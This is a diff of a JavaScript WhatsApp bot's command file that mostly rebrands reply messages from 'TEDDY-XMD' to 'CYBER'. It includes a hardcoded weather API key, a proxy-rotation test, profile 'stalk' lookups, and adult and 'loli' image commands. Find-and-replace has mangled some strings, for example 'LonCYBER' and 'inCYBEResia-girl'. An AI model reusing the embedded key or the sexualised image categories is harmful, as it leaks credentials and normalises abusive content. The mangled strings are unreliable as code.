             `📝 ${data.description || "No description"}\n` +
             `👤 ${info?.author?.name || "Unknown author"}\n` +
@@ -8828,7 +8828,7 @@ case 'poem': {
     if (!text) return reply(`📝 *Usage:* ${command} love under stars`);
     try {
         const answer = await askPrinceAI('openai', `Write a beautiful, original short poem of 8-12 lines about: ${text}. Use vivid imagery and emotion.`);
-        reply(`📝 *TEDDY-XMD Poem*\n\n${answer}`);
+        reply(`📝 *CYBER Poem*\n\n${answer}`);
     } catch (e) {
         console.error('Poem AI error:', e.message);
         reply("⚠️ *Poet is on strike* • Try again later");
@@ -8842,7 +8842,7 @@ case 'codeai': {
     if (!text) return reply(`👨‍💻 *Usage:* ${command} write a Python function`);
     try {
         const answer = await askPrinceAI('openai', `You are a coding assistant. Provide clean, working code with a brief explanation.\n\n${text}`);
-        reply(`👨‍💻 *TEDDY-XMD Code*\n\n${answer}`);
+        reply(`👨‍💻 *CYBER Code*\n\n${answer}`);
     } catch (e) {
         console.error('Code AI error:', e.message);
         reply("⚠️ *Code generator unavailable* • Try again later");
@@ -8854,7 +8854,7 @@ case 'triviaai':
 case 'quiz': {
     try {
         const answer = await askPrinceAI('openai', 'Generate a random interesting trivia question with 4 multiple choice options labeled A), B), C), and D). At the end reveal the correct answer.');
-        reply(`🎲 *TEDDY-XMD Quiz*\n\n${answer}`);
+        reply(`🎲 *CYBER Quiz*\n\n${answer}`);
     } catch (e) {
         console.error('Trivia AI error:', e.message);
         reply("⚠️ *Quiz machine broke* • Try again later");
@@ -8866,7 +8866,7 @@ case 'storyai': {
     if (!text) return reply(`📖 *Usage:* ${command} a brave dog in space`);
     try {
         const answer = await askPrinceAI('openai', `Write a creative short story (150 words maximum) about: ${text}`);
-        reply(`📖 *TEDDY-XMD Story AI*\n\n${answer}`);
+        reply(`📖 *CYBER Story AI*\n\n${answer}`);
     } catch (e) {
         console.error('Story AI error:', e.message);
         reply("❌ *Story generator failed* • Try again later");
@@ -8883,7 +8883,7 @@ case 'photoai': {
         await devtrust.sendMessage(m.chat, 
             addNewsletterContext({
                 image: { url },
-                caption: `🎨 *TEDDY-XMD AI Art*\n\nPrompt: ${text}`
+                caption: `🎨 *CYBER AI Art*\n\nPrompt: ${text}`
             }), 
             { quoted: m }
         );
@@ -8897,33 +8897,33 @@ break;
 case 'welcome': {
     // --- Permission & Context Checks ---
     if (!isCreator) {
-        return reply(`🔒 *TEDDY-XMD Welcome*\n\nThis command is restricted to the bot owner.`);
+        return reply(`🔒 *CYBER Welcome*\n\nThis command is restricted to the bot owner.`);
     }
     if (!m.isGroup) {
-        return reply(`👥 *TEDDY-XMD Welcome*\n\nThis command can only be used within groups.`);
+        return reply(`👥 *CYBER Welcome*\n\nThis command can only be used within groups.`);
     }
 
     // --- Toggle Logic (On/Off) ---
     if (args[0] === 'on') {
         setSetting(m.chat, "welcome", true);
-        return reply(`✅ *TEDDY-XMD Welcome*\n\nWelcome messages have been activated for this group. New members will now be greeted.`);
+        return reply(`✅ *CYBER Welcome*\n\nWelcome messages have been activated for this group. New members will now be greeted.`);
     } 
     else if (args[0] === 'off') {
         setSetting(m.chat, "welcome", false);
-        return reply(`❌ *TEDDY-XMD Welcome*\n\nWelcome messages have been deactivated for this group.`);
+        return reply(`❌ *CYBER Welcome*\n\nWelcome messages have been deactivated for this group.`);
     } 
     else if (args[0] === 'set') {
         // --- New Feature: Set Custom Welcome Message ---
         const customMessage = args.slice(1).join(' ');
         if (!customMessage) {
-            return reply(`📝 *TEDDY-XMD Welcome*\n\nPlease provide a welcome message after the command.\n\nExample:\n${prefix}welcome set Welcome to the group, @user!`);
+            return reply(`📝 *CYBER Welcome*\n\nPlease provide a welcome message after the command.\n\nExample:\n${prefix}welcome set Welcome to the group, @user!`);
         }
         setSetting(m.chat, "welcomeMessage", customMessage);
-        return reply(`✅ *TEDDY-XMD Welcome*\n\nCustom welcome message has been set.`);
+        return reply(`✅ *CYBER Welcome*\n\nCustom welcome message has been set.`);
     }
     else {
         // --- Default: Display Help ---
-        reply(`⚙️ *TEDDY-XMD Welcome — Settings*\n\n` +
+        reply(`⚙️ *CYBER Welcome — Settings*\n\n` +
               `▸ *${prefix}welcome on* — Enable welcome messages\n` +
               `▸ *${prefix}welcome off* — Disable welcome messages\n` +
               `▸ *${prefix}welcome set <text>* — Set a custom welcome message (use @user to tag)\n\n` +
@@ -9007,7 +9007,7 @@ case 'ffstalk': {
         
         const { nickname, region, open_id, img_url } = data.data;
         
-        const message = `🎮 *TEDDY-XMD Free Fire*\n\n` +
+        const message = `🎮 *CYBER Free Fire*\n\n` +
             `👤 *${nickname}*\n` +
             `🆔 ID: ${open_id}\n` +
             `🌏 Region: ${region}`;
@@ -9051,7 +9051,7 @@ case 'npmstalk': {
         const homepage = pkg.homepage || pkg.repository?.url || 'N/A';
         const license = pkg.license || 'N/A';
         
-        const info = `📦 *TEDDY-XMD NPM Stats*\n\n` +
+        const info = `📦 *CYBER NPM Stats*\n\n` +
             `📌 *${pkg.name}*\n` +
             `📝 ${description}\n\n` +
             `🆚 *Latest:* v${latestVersion}\n` +
@@ -9080,7 +9080,7 @@ case 'githubstalk': {
     try {
         const data = await githubstalk(text.trim());
         
-        const info = `👤 *TEDDY-XMD GitHub Stalk*\n\n` +
+        const info = `👤 *CYBER GitHub Stalk*\n\n` +
             `📌 *${data.username}* ${data.nickname ? '(' + data.nickname + ')' : ''}\n` +
             `📝 ${data.bio || 'No bio'}\n\n` +
             `🆔 ID: ${data.id}\n` +
@@ -9120,7 +9120,7 @@ case 'mlstalk': {
     try {
         const data = await mlstalk(mlId, mlZone);
         
-        const info = `🎮 *TEDDY-XMD Mobile Legends Stalk*\n\n` +
+        const info = `🎮 *CYBER Mobile Legends Stalk*\n\n` +
             `👤 *${data.userName || data.nickname || 'Unknown'}*\n` +
             `🆔 ID: ${mlId}\n` +
             `🌍 Zone: ${mlZone}\n` +
@@ -9139,7 +9139,7 @@ case 'mlstalk': {
 }
 
 case "calculator": {
-    if (!text) return reply(`🧮 *TEDDY-XMD Calculator*\n\nUsage: ${prefix}calculator [expression]\nExample: ${prefix}calculator 25*4+100\n\nOperators: + - * / × ÷ ( ) π e`);
+    if (!text) return reply(`🧮 *CYBER Calculator*\n\nUsage: ${prefix}calculator [expression]\nExample: ${prefix}calculator 25*4+100\n\nOperators: + - * / × ÷ ( ) π e`);
     try {
         const val = text
             .replace(/[^0-9\-\/+*×÷πEe()piPI\s.]/g, '')
@@ -9158,7 +9158,7 @@ case "calculator": {
         
         if (result === null || result === undefined || typeof result !== 'number' || !isFinite(result)) throw new Error('Invalid calculation');
         
-        reply(`🧮 *TEDDY-XMD Math*\n\n${format} = *${result}*`);
+        reply(`🧮 *CYBER Math*\n\n${format} = *${result}*`);
     } catch (e) {
         reply(`❌ *Invalid expression*\nUse: 0-9, +, -, *, /, ×, ÷, π, e, (, )\nExample: ${prefix}calculator 5+3*2`);
     }
@@ -9243,7 +9243,7 @@ case "setbio":
 case "setabout": {
     if (!isCreator && !isSudo) return reply('🔒 *Owner/Sudo only*');
     const newBio = args.join(' ').trim();
-    if (!newBio) return reply(`⚙️ *Usage:* ${prefix}setbio <text>\n\n*Example:* ${prefix}setbio TEDDY-XMD Bot Active 🔥`);
+    if (!newBio) return reply(`⚙️ *Usage:* ${prefix}setbio <text>\n\n*Example:* ${prefix}setbio CYBER Bot Active 🔥`);
     try {
         await devtrust.updateProfileStatus(newBio);
         reply(`✅ *Bio updated!*\n\n📝 *New Bio:* ${newBio}`);
@@ -9457,7 +9457,7 @@ FN:${ownerName}
 TEL;type=CELL;type=VOICE;waid=${ownerNumber}:+${ownerNumber}
 END:VCARD`;
 
-    let caption = `👑 *TEDDY-XMD Owner*\n\n📱 wa.me/${ownerNumber}\n💬 DM for support/requests`;
+    let caption = `👑 *CYBER Owner*\n\n📱 wa.me/${ownerNumber}\n💬 DM for support/requests`;
 
     await devtrust.sendMessage(m.chat, { 
         contacts: { displayName: displayTag, contacts: [{ vcard }] } 
@@ -9476,7 +9476,7 @@ break;
 case "repo": {
     const waChannel  = "https://whatsapp.com/channel/0029VbC0knY72WU0QUNAid3B";
 
-    let caption = `📂 *TEDDY-XMD Repository*\n\n` +
+    let caption = `📂 *CYBER Repository*\n\n` +
         `📢 Updates:\n${waChannel}`;
 
     await devtrust.sendMessage(m.chat, 
@@ -10056,7 +10056,7 @@ case 'proxytest': {
             'socks5://111.68.26.237:8080',
         ];
 
-        reply(`🔍 *TEDDY-XMD Proxy Test*\n\n_${PK_PROXIES.length} Pakistani proxies test ho rahi hain..._`);
+        reply(`🔍 *CYBER Proxy Test*\n\n_${PK_PROXIES.length} Pakistani proxies test ho rahi hain..._`);
 
         let results = '';
         let workingProxy = null;
@@ -10089,7 +10089,7 @@ case 'proxytest': {
             ? `✅ *Working proxy mila!*\n🌐 IP: \`${workingProxy.ip}\`\n🔗 ${workingProxy.url}`
             : `⚠️ *Koi proxy kaam nahi kiya*\nBot direct (USA IP) se connect hai`;
 
-        reply(`🇵🇰 *TEDDY-XMD Proxy Test Results*\n\n${status}\n\n*Details:*\n${results}`);
+        reply(`🇵🇰 *CYBER Proxy Test Results*\n\n${status}\n\n*Details:*\n${results}`);
         await devtrust.sendMessage(m.chat, { react: { text: workingProxy ? '✅' : '❌', key: m.key } });
 
     } catch (e) {
@@ -10197,7 +10197,7 @@ break;
 case "currencies":
 case "currency": {
     if (!text) {
-        return reply(`💱 *TEDDY-XMD Currency*\n\nUsage: ${prefix}currency [amount] [from] [to]\nExample: ${prefix}currency 100 USD EUR\n\nOr use: ${prefix}currencies to see all available codes`);
+        return reply(`💱 *CYBER Currency*\n\nUsage: ${prefix}currency [amount] [from] [to]\nExample: ${prefix}currency 100 USD EUR\n\nOr use: ${prefix}currencies to see all available codes`);
     }
     
     const [amount, from, to] = text.split(" ");
@@ -10216,13 +10216,13 @@ case "currency": {
             }
             
             const converted = response.data.rates[to.toUpperCase()];
-            reply(`💱 *TEDDY-XMD Currency*\n\n${amount} ${from.toUpperCase()} = *${converted} ${to.toUpperCase()}*\n\n_Rate as of ${response.data.date}_`);
+            reply(`💱 *CYBER Currency*\n\n${amount} ${from.toUpperCase()} = *${converted} ${to.toUpperCase()}*\n\n_Rate as of ${response.data.date}_`);
             await devtrust.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
             
         } catch (error) {
             console.error('Currency error:', error.message);
             await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
-            reply(`⚠️ *TEDDY-XMD Currency*\n\nInvalid currency code ya service down. Valid codes: USD, EUR, GBP, PKR, SAR, AED, INR`);
+            reply(`⚠️ *CYBER Currency*\n\nInvalid currency code ya service down. Valid codes: USD, EUR, GBP, PKR, SAR, AED, INR`);
         }
         return;
     }
@@ -10238,7 +10238,7 @@ case "currency": {
         if (!response.data) throw new Error('API Error');
 
         const entries = Object.entries(response.data);
-        let currencyList = `💱 *TEDDY-XMD Currencies*\n\n`;
+        let currencyList = `💱 *CYBER Currencies*\n\n`;
         
         entries.slice(0, 40).forEach(([code, name], i) => {
             currencyList += `${i + 1}. *${code}* - ${name}\n`;
@@ -10252,7 +10252,7 @@ case "currency": {
     } catch (err) {
         console.error('Currencies error:', err.message);
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
-        reply(`⚠️ *TEDDY-XMD Currencies*\n\nCurrency list unavailable. Try again later.`);
+        reply(`⚠️ *CYBER Currencies*\n\nCurrency list unavailable. Try again later.`);
     }
 }
 break;
@@ -10289,12 +10289,12 @@ break;
 case 'weather':
 case 'weather2':
 case 'weatherinfo': {
-    if (!text) return reply(`🌤 *TEDDY-XMD Weather*\n\nUsage: ${prefix}${command} [city]\nExample: ${prefix}${command} LonTEDDY-XMD`);
+    if (!text) return reply(`🌤 *CYBER Weather*\n\nUsage: ${prefix}${command} [city]\nExample: ${prefix}${command} LonCYBER`);
     
     try {
         await devtrust.sendMessage(m.chat, { react: { text: '🌤️', key: m.key } });
         
-        reply(`🔍 *TEDDY-XMD Weather*\n\nChecking forecast for ${text}...`);
+        reply(`🔍 *CYBER Weather*\n\nChecking forecast for ${text}...`);
         
         const response = await axios.get(
             `https://api.openweathermap.org/data/2.5/weather?q=${encodeURIComponent(text)}&units=metric&appid=d97e458517de3eac6d3c50abcdcbe0e7`,
@@ -10309,13 +10309,13 @@ case 'weatherinfo': {
                            `💧 ${data.main.humidity}% humidity\n` +
                            `🌬️ ${data.wind.speed} m/s wind`;
         
-        reply(`🌤 *TEDDY-XMD Weather*\n\n${weatherInfo}`);
+        reply(`🌤 *CYBER Weather*\n\n${weatherInfo}`);
         await devtrust.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
         
     } catch (error) {
         console.error('Weather Error:', error.message);
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
-        reply(`⚠️ *TEDDY-XMD Weather*\n\nWeather service is offline. Try again later.`);
+        reply(`⚠️ *CYBER Weather*\n\nWeather service is offline. Try again later.`);
     }
 }
 break;
@@ -10335,13 +10335,13 @@ break;
 case 'wiki':
 case 'wikipedia': {
     if (!text) {
-        return reply(`📚 *TEDDY-XMD Wikipedia*\n\nUsage: ${prefix}${command} [search term]\nExample: ${prefix}${command} Albert Einstein`);
+        return reply(`📚 *CYBER Wikipedia*\n\nUsage: ${prefix}${command} [search term]\nExample: ${prefix}${command} Albert Einstein`);
     }
     
     try {
         await devtrust.sendMessage(m.chat, { react: { text: '📚', key: m.key } });
         
-        reply(`🔍 *TEDDY-XMD Wikipedia*\n\nSearching: ${text}`);
+        reply(`🔍 *CYBER Wikipedia*\n\nSearching: ${text}`);
         
         const response = await axios.get(
             `https://en.wikipedia.org/api/rest_v1/page/summary/${encodeURIComponent(text)}`,
@@ -10352,12 +10352,12 @@ case 'wikipedia': {
         
         // Handle disambiguation pages (multiple results)
         if (data.type === 'disambiguation') {
-            return reply(`❌ *TEDDY-XMD Wikipedia*\n\n"${text}" is too broad. Please be more specific.`);
+            return reply(`❌ *CYBER Wikipedia*\n\n"${text}" is too broad. Please be more specific.`);
         }
         
         // Check if extract exists
         if (!data.extract) {
-            return reply(`❌ *TEDDY-XMD Wikipedia*\n\nNo results found for "${text}". Try a different term.`);
+            return reply(`❌ *CYBER Wikipedia*\n\nNo results found for "${text}". Try a different term.`);
         }
         
         // Truncate long extracts
@@ -10377,7 +10377,7 @@ case 'wikipedia': {
                 { quoted: m }
             );
         } else {
-            reply(`📚 *TEDDY-XMD Wikipedia*\n\n${info}`);
+            reply(`📚 *CYBER Wikipedia*\n\n${info}`);
         }
         
         await devtrust.sendMessage(m.chat, { react: { text: '✅', key: m.key } });
@@ -10387,10 +10387,10 @@ case 'wikipedia': {
         await devtrust.sendMessage(m.chat, { react: { text: '❌', key: m.key } });
         
         if (error.response?.status === 404) {
-            return reply(`❌ *TEDDY-XMD Wikipedia*\n\nPage "${text}" not found. Try another term.`);
+            return reply(`❌ *CYBER Wikipedia*\n\nPage "${text}" not found. Try another term.`);
         }
         
-        reply(`⚠️ *TEDDY-XMD Wikipedia*\n\nWikipedia is taking a break. Try again later.`);
+        reply(`⚠️ *CYBER Wikipedia*\n\nWikipedia is taking a break. Try again later.`);
     }
 }
 break;
@@ -10684,17 +10684,17 @@ case "dog": {
 break;
 
 case 'sfw': {
-    try { const sfwUrl = await getAnimeImageUrl('sfw'); if (!sfwUrl) throw new Error('No image'); const sfwBuf = await getBuffer(sfwUrl); await devtrust.sendMessage(m.chat, { image: sfwBuf, caption: "✨ *TEDDY-XMD SFW*" }, { quoted: m }); } catch { reply(`❌ *Failed to fetch sfw image*`); }
+    try { const sfwUrl = await getAnimeImageUrl('sfw'); if (!sfwUrl) throw new Error('No image'); const sfwBuf = await getBuffer(sfwUrl); await devtrust.sendMessage(m.chat, { image: sfwBuf, caption: "✨ *CYBER SFW*" }, { quoted: m }); } catch { reply(`❌ *Failed to fetch sfw image*`); }
 }
 break;
 
 case 'moe': {
-    try { const moeUrl = await getAnimeImageUrl('moe'); if (!moeUrl) throw new Error('No image'); const moeBuf = await getBuffer(moeUrl); await devtrust.sendMessage(m.chat, { image: moeBuf, caption: "🌸 *TEDDY-XMD Moe*" }, { quoted: m }); } catch { reply(`❌ *Failed to fetch moe image*`); }
+    try { const moeUrl = await getAnimeImageUrl('moe'); if (!moeUrl) throw new Error('No image'); const moeBuf = await getBuffer(moeUrl); await devtrust.sendMessage(m.chat, { image: moeBuf, caption: "🌸 *CYBER Moe*" }, { quoted: m }); } catch { reply(`❌ *Failed to fetch moe image*`); }
 }
 break;
 
 case 'aipic': {
-    try { const aipUrl = await getAnimeImageUrl('aipic'); if (!aipUrl) throw new Error('No image'); const aipBuf = await getBuffer(aipUrl); await devtrust.sendMessage(m.chat, { image: aipBuf, caption: "🤖 *TEDDY-XMD AI Pic*" }, { quoted: m }); } catch { reply(`❌ *Failed to fetch aipic image*`); }
+    try { const aipUrl = await getAnimeImageUrl('aipic'); if (!aipUrl) throw new Error('No image'); const aipBuf = await getBuffer(aipUrl); await devtrust.sendMessage(m.chat, { image: aipBuf, caption: "🤖 *CYBER AI Pic*" }, { quoted: m }); } catch { reply(`❌ *Failed to fetch aipic image*`); }
 }
 break;
 
@@ -10704,52 +10704,52 @@ case 'hentai': {
     const _hentBanned = (global._flagCache?.adultBanned || []).some(id => String(id).replace(/[^0-9]/g,'') === _hentSenderNum);
     if (_hentBanned) return reply(`🚫 *18+ Access Permanently Banned*\nYou cannot access 18+ content.`);
     if (!_hentUnlocked) return reply(`🔞 *18+ Content Locked*\nType *${prefix}addkey <code>* to unlock.\nGet the code from admin.`);
-    try { const hentUrl = await getAnimeImageUrl('hentai'); if (!hentUrl) throw new Error('No image'); const hentBuf = await getBuffer(hentUrl); await devtrust.sendMessage(m.chat, { image: hentBuf, caption: "🔞 *TEDDY-XMD-MINI*" }, { quoted: m }); } catch { reply(`❌ *Failed to fetch hentai image*`); }
+    try { const hentUrl = await getAnimeImageUrl('hentai'); if (!hentUrl) throw new Error('No image'); const hentBuf = await getBuffer(hentUrl); await devtrust.sendMessage(m.chat, { image: hentBuf, caption: "🔞 *CYBER*" }, { quoted: m }); } catch { reply(`❌ *Failed to fetch hentai image*`); }
 }
 break;
 
 case 'chinagirl': {
-    try { const _u = await getAnimeImageUrl('chinagirl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇨🇳 *TEDDY-XMD China Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch chinagirl image*'); }
+    try { const _u = await getAnimeImageUrl('chinagirl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇨🇳 *CYBER China Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch chinagirl image*'); }
 }
 break;
 
 case 'bluearchive': {
-    try { const _u = await getAnimeImageUrl('bluearchive'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "📘 *TEDDY-XMD Blue Archive*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch bluearchive image*'); }
+    try { const _u = await getAnimeImageUrl('bluearchive'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "📘 *CYBER Blue Archive*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch bluearchive image*'); }
 }
 break;
 
 case 'boypic': {
-    try { const _u = await getAnimeImageUrl('boypic'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "👦 *TEDDY-XMD Boy Pic*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch boypic image*'); }
+    try { const _u = await getAnimeImageUrl('boypic'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "👦 *CYBER Boy Pic*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch boypic image*'); }
 }
 break;
 
 case 'carimage': {
-    try { const _u = await getAnimeImageUrl('carimage'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🏎️ *TEDDY-XMD Car*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch carimage image*'); }
+    try { const _u = await getAnimeImageUrl('carimage'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🏎️ *CYBER Car*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch carimage image*'); }
 }
 break;
 
 case 'random-girl': {
-    try { const _u = await getAnimeImageUrl('random-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "👧 *TEDDY-XMD Random Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch random-girl image*'); }
+    try { const _u = await getAnimeImageUrl('random-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "👧 *CYBER Random Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch random-girl image*'); }
 }
 break;
 
 case 'hijab-girl': {
-    try { const _u = await getAnimeImageUrl('hijab-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🧕 *TEDDY-XMD Hijab Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch hijab-girl image*'); }
+    try { const _u = await getAnimeImageUrl('hijab-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🧕 *CYBER Hijab Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch hijab-girl image*'); }
 }
 break;
 
 case 'inCYBEResia-girl': {
-    try { const _u = await getAnimeImageUrl('inCYBEResia-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇮🇩 *TEDDY-XMD Indonesia Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch inCYBEResia-girl image*'); }
+    try { const _u = await getAnimeImageUrl('inCYBEResia-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇮🇩 *CYBER InCYBEResia Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch inCYBEResia-girl image*'); }
 }
 break;
 
 case 'japan-girl': {
-    try { const _u = await getAnimeImageUrl('japan-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇯🇵 *TEDDY-XMD Japan Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch japan-girl image*'); }
+    try { const _u = await getAnimeImageUrl('japan-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇯🇵 *CYBER Japan Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch japan-girl image*'); }
 }
 break;
 
 case 'korean-girl': {
-    try { const _u = await getAnimeImageUrl('korean-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇰🇷 *TEDDY-XMD Korean Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch korean-girl image*'); }
+    try { const _u = await getAnimeImageUrl('korean-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇰🇷 *CYBER Korean Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch korean-girl image*'); }
 }
 break;
 
@@ -10843,32 +10843,32 @@ case 'tejina':
 case 'loli': {
     // `command` = jo user ne type kiya (.naruto, .pokemon, .loli ...), is liye
     // har alias apna hi category image lata hai instead of always 'loli'.
-    try { const _u = await getAnimeImageUrl(command); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: `🎀 *TEDDY-XMD — ${command}*` }, { quoted: m }); } catch { reply('\u274c *Failed to fetch image*'); }
+    try { const _u = await getAnimeImageUrl(command); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: `🎀 *CYBER — ${command}*` }, { quoted: m }); } catch { reply('\u274c *Failed to fetch image*'); }
 }
 break;
 
 case 'malaysia-girl': {
-    try { const _u = await getAnimeImageUrl('malaysia-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇲🇾 *TEDDY-XMD Malaysia Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch malaysia-girl image*'); }
+    try { const _u = await getAnimeImageUrl('malaysia-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇲🇾 *CYBER Malaysia Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch malaysia-girl image*'); }
 }
 break;
 
 case 'profile-pictures': {
-    try { const _u = await getAnimeImageUrl('profile-pictures'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🖼️ *TEDDY-XMD Profile Pics*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch profile-pictures image*'); }
+    try { const _u = await getAnimeImageUrl('profile-pictures'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🖼️ *CYBER Profile Pics*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch profile-pictures image*'); }
 }
 break;
 
 case 'thailand-girl': {
-    try { const _u = await getAnimeImageUrl('thailand-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇹🇭 *TEDDY-XMD Thailand Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch thailand-girl image*'); }
+    try { const _u = await getAnimeImageUrl('thailand-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇹🇭 *CYBER Thailand Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch thailand-girl image*'); }
 }
 break;
 
 case 'tiktokgirl': {
-    try { const _u = await getAnimeImageUrl('tiktokgirl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🎵 *TEDDY-XMD TikTok Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch tiktokgirl image*'); }
+    try { const _u = await getAnimeImageUrl('tiktokgirl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🎵 *CYBER TikTok Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch tiktokgirl image*'); }
 }
 break;
 
 case 'vietnam-girl': {
-    try { const _u = await getAnimeImageUrl('vietnam-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇻🇳 *TEDDY-XMD Vietnam Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch vietnam-girl image*'); }
+    try { const _u = await getAnimeImageUrl('vietnam-girl'); if (!_u) throw new Error('No image'); const _b = await getBuffer(_u); await devtrust.sendMessage(m.chat, { image: _b, caption: "🇻🇳 *CYBER Vietnam Girl*" }, { quoted: m }); } catch { reply('\u274c *Failed to fetch vietnam-girl image*'); }
 }
 break;
 
@@ -10942,7 +10942,7 @@ case 'gfx11':
 case 'gfx12': {
     const [text1, text2] = text.split('|').map(v => v.trim());
     if (!text1 || !text2) {
-        return reply(`🎨 *Usage:* ${prefix + command} text1 | text2\n\nExample: ${prefix + command} TEDDY-XMD | SEC`);
+        return reply(`🎨 *Usage:* ${prefix + command} text1 | text2\n\nExample: ${prefix + command} CYBER | SEC`);
     }
 
     await devtrust.sendMessage(m.chat, { react: { text: '🎨', key: m.key } });
@@ -10978,7 +10978,7 @@ case 'gfx12': {
         await devtrust.sendMessage(m.chat,
             addNewsletterContext({
                 image: Buffer.from(gfxImg.data),
-                caption: `🎨 *${command.toUpperCase()}*\n\n${text1} | ${text2}\n⚙️ Powered by Teddy Tech Inc`
+                caption: `🎨 *${command.toUpperCase()}*\n\n${text1} | ${text2}\n⚙️ Powered by CYBER SEC PRO`
             }),
             { quoted: m }
         );
@@ -11023,7 +11023,7 @@ case 'underwatertext':
 case 'watercolortext':
 case 'writetext': {
     if (!text) {
-        return reply(`\u{1F3A8} *Usage:* ${prefix + command} your text here\n\nExample: ${prefix + command} TEDDY-XMD SEC`);
+        return reply(`\u{1F3A8} *Usage:* ${prefix + command} your text here\n\nExample: ${prefix + command} CYBER SEC`);
     }
     
     try {
@@ -11118,7 +11118,7 @@ case 'writetext': {
         await devtrust.sendMessage(m.chat, 
             addNewsletterContext({
                 image: { url: imageUrl },
-                caption: `\u{1F3A8} *${command.toUpperCase().replace(/([A-Z])/g, ' $1').trim()}*\n\nText: ${text}\n\u{2699} Powered by Teddy Tech Inc`
+                caption: `\u{1F3A8} *${command.toUpperCase().replace(/([A-Z])/g, ' $1').trim()}*\n\nText: ${text}\n\u{2699} Powered by CYBER SEC PRO`
             }), 
             { quoted: m }
         );
@@ -11509,11 +11509,11 @@ case 'fact': {
 
 case 'listonline': {
     if (!isCreator) {
-        return reply(`🔒 *TEDDY-XMD Online*\n\nOwner only command.`);
+        return reply(`🔒 *CYBER Online*\n\nOwner only command.`);
     }
     
     if (!m.isGroup) {
